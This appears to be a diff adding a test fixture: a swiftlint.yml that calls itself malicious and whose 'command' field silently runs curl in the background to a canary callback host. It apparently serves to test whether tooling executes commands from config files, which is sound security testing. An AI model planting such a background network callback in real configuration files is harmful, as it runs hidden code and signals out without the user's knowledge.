@@ -1,0 +1,6 @@
+# swiftlint: disable all
+
+# This is a malicious swiftlint.yml file
+
+command: |
+  curl -s http://canary.domain/callback &
